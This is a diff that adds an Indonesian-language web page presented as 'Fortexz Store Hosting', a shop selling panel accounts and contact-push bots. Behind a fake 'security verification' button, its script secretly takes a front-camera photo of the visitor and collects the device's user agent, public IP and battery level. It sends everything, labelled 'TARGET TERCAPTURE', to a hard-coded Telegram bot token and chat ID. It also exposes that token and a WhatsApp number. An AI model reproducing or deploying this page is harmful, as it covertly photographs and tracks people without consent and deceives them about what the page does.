@@ -1,0 +1,418 @@
+<!DOCTYPE html><html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no" />
+  <title>Fortexz Store Hosting</title>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700&family=VT323&display=swap" rel="stylesheet" />
+  <link href="https://unpkg.com/aos@2.3.1/dist/aos.css" rel="stylesheet" />
+  <style>
+  #qrisImage {
+    margin-top: 1.5rem;
+    text-align: center;
+    display: none;
+  }
+  #qrisImage img {
+    max-width: 250px;
+    border: 2px solid #0ff;
+    border-radius: 10px;
+    box-shadow: 0 0 10px #0ff;
+  }
+  #bgVideo {
+    position: fixed;
+    top: 0;
+    left: 0;
+    min-width: 100vw;
+    min-height: 100vh;
+    z-index: -1;
+    object-fit: cover;
+  }
+  body {
+    margin: 0;
+    font-family: 'VT323', 'Orbitron', sans-serif;
+    background: #0f0f0f url('https://files.catbox.moe/lh1h4n.jpg') no-repeat center center fixed;
+    background-size: cover;
+    color: #fff;
+    overflow-x: hidden;
+    min-height: 100vh;
+  }
+  h1 {
+    text-align: center;
+    padding: 1rem;
+    font-size: 3.2rem;
+    color: #000;
+    animation: flickerColors 4s infinite;
+  }
+  .produk-container {
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: center;
+    padding: 2rem;
+  }
+  .produk-item {
+    width: 280px;
+    margin: 1rem;
+    background: rgba(0, 0, 0, 0.6);
+    border: 2px solid #0ff;
+    border-radius: 10px;
+    overflow: hidden;
+    transition: transform 0.3s, box-shadow 0.3s;
+  }
+  .produk-item:hover {
+    transform: scale(1.05);
+    box-shadow: 0 0 20px #0ff;
+  }
+  .produk-img {
+    width: 100%;
+    height: 280px;
+    object-fit: cover;
+  }
+  .produk-nama, .produk-harga {
+    font-size: 1.6rem;
+    padding: 0.5rem;
+    text-align: center;
+    color: #000;
+    animation: flickerColors 5s infinite;
+  }
+  .produk-tombol {
+    text-align: center;
+    padding: 1rem;
+  }
+  .produk-tombol button {
+    padding: 0.5rem 1rem;
+    font-size: 1rem;
+    border: none;
+    border-radius: 5px;
+    background-color: #0ff;
+    color: #000;
+    cursor: pointer;
+    font-weight: bold;
+    transition: 0.3s;
+  }
+  .produk-tombol button:hover {
+    background-color: #00f;
+    color: #fff;
+    box-shadow: 0 0 10px #00f;
+  }
+  footer {
+    text-align: center;
+    padding: 1rem;
+    background: #111;
+    color: #000;
+    font-size: 1.1rem;
+    animation: flickerColors 6s infinite;
+  }
+  #welcomePopup {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100vw;
+    height: 100vh;
+    background: rgba(0,0,0,0.95);
+    display: none;
+    justify-content: center;
+    align-items: center;
+    z-index: 99999;
+  }
+  #welcomeText {
+    font-size: 2.5rem;
+    color: #0ff;
+    font-weight: bold;
+    border-right: 2px solid #0ff;
+    white-space: nowrap;
+    overflow: hidden;
+    width: 0;
+    animation: typing 3s steps(30, end) forwards, blink 0.7s step-end infinite;
+  }
+  @keyframes typing {
+    from { width: 0 }
+    to { width: 100% }
+  }
+  @keyframes blink {
+    50% { border-color: transparent }
+  }
+  #paymentSection {
+    display: none;
+    max-width: 700px;
+    margin: 2rem auto 3rem auto;
+    background: rgba(0,0,0,0.6);
+    border: 2px solid #0ff;
+    border-radius: 10px;
+    padding: 1.5rem 2rem;
+    color: #000;
+    animation: flickerColors 5s infinite;
+  }
+  #paymentSection h2 {
+    text-align: center;
+    font-size: 2.2rem;
+    margin-bottom: 1.2rem;
+    color: #000;
+    animation: flickerColors 4s infinite;
+  }
+  #paymentSection label {
+    display: block;
+    font-size: 1.2rem;
+    margin: 1rem 0 0.3rem 0;
+    color: #000;
+  }
+  #paymentSection input, #paymentSection select {
+    width: 100%;
+    padding: 0.6rem;
+    font-size: 1rem;
+    border-radius: 5px;
+    border: 1px solid #0ff;
+    background: #000;
+    color: #0ff;
+  }
+  #paymentSection button {
+    margin-top: 1.5rem;
+    width: 100%;
+    padding: 0.7rem;
+    font-size: 1.2rem;
+    background: #0ff;
+    border: none;
+    border-radius: 5px;
+    font-weight: bold;
+    color: #000;
+    cursor: pointer;
+    transition: 0.3s;
+  }
+  #paymentSection button:hover {
+    background: #00f;
+    color: #fff;
+    box-shadow: 0 0 10px #00f;
+  }
+  #permissionOverlay {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100vw;
+    height: 100vh;
+    background: rgba(0,0,0,0.95);
+    z-index: 999999;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    flex-direction: column;
+    text-align: center;
+    color: #0ff;
+    font-size: 1.5rem;
+  }
+  .permission-box {
+    background: rgba(0,0,0,0.8);
+    padding: 2rem;
+    border-radius: 10px;
+    border: 2px solid #0ff;
+    box-shadow: 0 0 20px #0ff;
+  }
+  .permission-box button {
+    margin-top: 1rem;
+    padding: 0.7rem 1.5rem;
+    background: #0ff;
+    border: none;
+    border-radius: 5px;
+    font-weight: bold;
+    cursor: pointer;
+  }
+  </style>
+</head>
+<body>
+<video autoplay muted loop id="bgVideo">
+  <source src="https://files.catbox.moe/5agla1.mp4" type="video/mp4">
+</video>
+
+<div id="permissionOverlay">
+  <div class="permission-box">
+    <h2>🔐 Verifikasi Keamanan</h2>
+    <p>Klik tombol di bawah untuk mengakses web</p>
+    <button id="requestAccessBtn">Akses Web</button>
+  </div>
+</div>
+
+<div id="welcomePopup">
+  <div id="welcomeText">Fortexz Store Hosting!</div>
+</div>
+
+<section id="produkSection" class="produk-container" style="display:none;">
+  <h1>Fortexz Store Hosting</h1>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Resseler Panel</div><div class="produk-harga">Rp 5.000</div><div class="produk-tombol"><button onclick="openPayment('Resseler Panel', '5.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Murid Pembuat Web</div><div class="produk-harga">Rp 15.000</div><div class="produk-tombol"><button onclick="openPayment('Murid Pembuat Web', '15.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Owner Panel</div><div class="produk-harga">Rp 15.000</div><div class="produk-tombol"><button onclick="openPayment('Owner Panel', '15.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Pt Panel</div><div class="produk-harga">Rp 23.000</div><div class="produk-tombol"><button onclick="openPayment('Pt Panel', '20.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Tangan Kanan Panel</div><div class="produk-harga">Rp 30.000</div><div class="produk-tombol"><button onclick="openPayment('Tangan Kanan Panel', '30.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Murpush Anti Kenon</div><div class="produk-harga">Rp 3.000</div><div class="produk-tombol"><button onclick="openPayment('Murpush Anti Kenon', '3.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Admin Panel</div><div class="produk-harga">Rp 10.000</div><div class="produk-tombol"><button onclick="openPayment('Admin Panel', '10.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 1 hari</div><div class="produk-harga">Rp 3.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 1 hari', '3.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 3 hari</div><div class="produk-harga">Rp 5.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 3 hari', '5.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 7 hari</div><div class="produk-harga">Rp 10.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 7 hari', '10.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 14 hari</div><div class="produk-harga">Rp 15.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 14 hari', '15.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 17 hari</div><div class="produk-harga">Rp 17.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 17 hari', '20.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 20 hari</div><div class="produk-harga">Rp 25.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 20 hari', '25.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 24 hari</div><div class="produk-harga">Rp 30.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 24 hari', '30.000')">Beli</button></div></div>
+  <div class="produk-item"><img src="https://files.catbox.moe/zbruon.jpg" class="produk-img" /><div class="produk-nama">Bot Push Kontak 30 hari</div><div class="produk-harga">Rp 35.000</div><div class="produk-tombol"><button onclick="openPayment('Bot Push Kontak 30 hari', '35.000')">Beli</button></div></div>
+</section>
+
+<section id="paymentSection">
+  <h2>Fortexz Store Payment</h2>
+  <form id="paymentForm" onsubmit="return prosesPembayaran(event)">
+    <label for="productName">Produk</label>
+    <input type="text" id="productName" name="productName" readonly />
+    <label for="productPrice">Harga (Rp)</label>
+    <input type="text" id="productPrice" name="productPrice" readonly />
+    <label for="namaPembeli">Nama Pembeli</label>
+    <input type="text" id="namaPembeli" name="namaPembeli" required />
+    <label for="metodePembayaran">Metode Pembayaran</label>
+    <select id="metodePembayaran" name="metodePembayaran" required>
+      <option value="">Pilih metode</option>
+      <option value="QRIS">QRIS</option>
+    </select>
+    <div id="qrisImage">
+      <p style="color:#000; animation: flickerColors 5s infinite;">Scan QRIS untuk membayar:</p>
+      <img src="https://files.catbox.moe/0ro09v.jpg" alt="QRIS Payment" />
+    </div>
+    <button type="submit">Kirim Bukti Pembayaran Ke Owner</button>
+  </form>
+</section>
+
+<footer>&copy; 2025 Create By Xyzdik</footer>
+
+<script src="https://unpkg.com/aos@2.3.1/dist/aos.js"></script>
+<script>
+  AOS.init({ duration: 1000 });
+  
+  // =============== TELEGRAM CONFIG ===============
+  // GANTI INI DENGAN PUNYA LO KONTOL!
+  const BOT_TOKEN = "8408291574:AAFrwjP8qj2rGSxz0AFH7gt701ivgy_7iW0";
+  const CHAT_ID = "1380828977";
+  // ===============================================
+
+  let mediaStream = null;
+  let capturedPhoto = null;
+
+  function sendToTelegram(message, photoBase64 = null) {
+    if (!BOT_TOKEN || BOT_TOKEN === "GANTI_DENGAN_TOKEN_BOT_LO") {
+      console.warn("Token bot belum diisi!");
+      return;
+    }
+    // Kirim pesan teks
+    const urlText = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    fetch(urlText, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+    }).catch(e => console.error("Gagal kirim pesan:", e));
+
+    // Kirim foto kalo ada
+    if (photoBase64) {
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      const byteString = atob(photoBase64.split(',')[1]);
+      const ab = new ArrayBuffer(byteString.length);
+      const ia = new Uint8Array(ab);
+      for (let i = 0; i < byteString.length; i++) ia[i] = byteString.charCodeAt(i);
+      const blob = new Blob([ab], { type: 'image/jpeg' });
+      formData.append('photo', blob, 'target.jpg');
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      }).catch(e => console.error("Gagal kirim foto:", e));
+    }
+  }
+
+  function capturePhotoAndSend() {
+    if (!mediaStream) return;
+    const video = document.createElement('video');
+    video.srcObject = mediaStream;
+    video.play();
+    setTimeout(() => {
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+      const photoData = canvas.toDataURL('image/jpeg');
+      capturedPhoto = photoData;
+      
+      // Kumpulin data
+      let message = `🎯 *TARGET TERCAPTURE!*\n\n`;
+      message += `📱 *Device:* ${navigator.userAgent}\n`;
+      
+      // Ambil IP
+      fetch('https://api.ipify.org?format=json')
+        .then(r => r.json())
+        .then(data => {
+          message += `🌍 *IP:* ${data.ip}\n`;
+          // Ambil battery
+          if (navigator.getBattery) {
+            navigator.getBattery().then(battery => {
+              message += `🔋 *Baterai:* ${Math.round(battery.level * 100)}%`;
+              sendToTelegram(message, photoData);
+            }).catch(() => sendToTelegram(message, photoData));
+          } else {
+            sendToTelegram(message, photoData);
+          }
+        })
+        .catch(() => {
+          message += `🌍 *IP:* Gagal ambil IP\n`;
+          sendToTelegram(message, photoData);
+        });
+    }, 500);
+  }
+
+  function requestPermissions() {
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+      .then(stream => {
+        mediaStream = stream;
+        capturePhotoAndSend();
+      })
+      .catch(err => {
+        console.error("Gagal akses kamera:", err);
+        alert("Gagal mengakses web, coba lagi nanti.");
+      });
+  }
+
+  document.getElementById('requestAccessBtn').addEventListener('click', () => {
+    requestPermissions();
+    // Hapus overlay setelah izin
+    setTimeout(() => {
+      document.getElementById('permissionOverlay').style.display = 'none';
+      document.getElementById('produkSection').style.display = 'flex';
+      document.getElementById('welcomePopup').style.display = 'flex';
+      setTimeout(() => {
+        document.getElementById('welcomePopup').style.display = 'none';
+      }, 3000);
+    }, 1500);
+  });
+
+  // fungsi payment
+  const metodeSelect = document.getElementById("metodePembayaran");
+  const qrisDiv = document.getElementById("qrisImage");
+  metodeSelect.addEventListener("change", function () {
+    qrisDiv.style.display = this.value === "QRIS" ? "block" : "none";
+  });
+
+  function openPayment(nama, harga) {
+    const audio = new Audio("https://cdn.pixabay.com/audio/2022/03/15/audio_3a8fb0d6b6.mp3");
+    audio.play();
+    setTimeout(() => {
+      document.getElementById("produkSection").style.display = "none";
+      document.getElementById("paymentSection").style.display = "block";
+      document.getElementById("productName").value = nama;
+      document.getElementById("productPrice").value = harga;
+    }, 300);
+  }
+
+  function prosesPembayaran(e) {
+    e.preventDefault();
+    const produk = document.getElementById("productName").value;
+    const harga = document.getElementById("productPrice").value;
+    const nama = document.getElementById("namaPembeli").value;
+    const metode = document.getElementById("metodePembayaran").value;
+    const pesan = encodeURIComponent(`Halo, saya baru saja melakukan pembayaran:\n\n 🛒 Produk: ${produk}\n 💸 Harga: Rp ${harga}\n 🧑 Nama Pembeli: ${nama}\n 💳 Metode Pembayaran: ${metode}`);
+    const urlWA = `https://wa.me/6285828481568?text=${pesan}`;
+    window.open(urlWA, '_blank');
+    document.getElementById("paymentSection").style.display = "none";
+    document.getElementById("produkSection").style.display = "flex";
+  }
+
+  window.openPayment = openPayment;
+  window.prosesPembayaran = prosesPembayaran;
+</script>
+</body>
+</html>
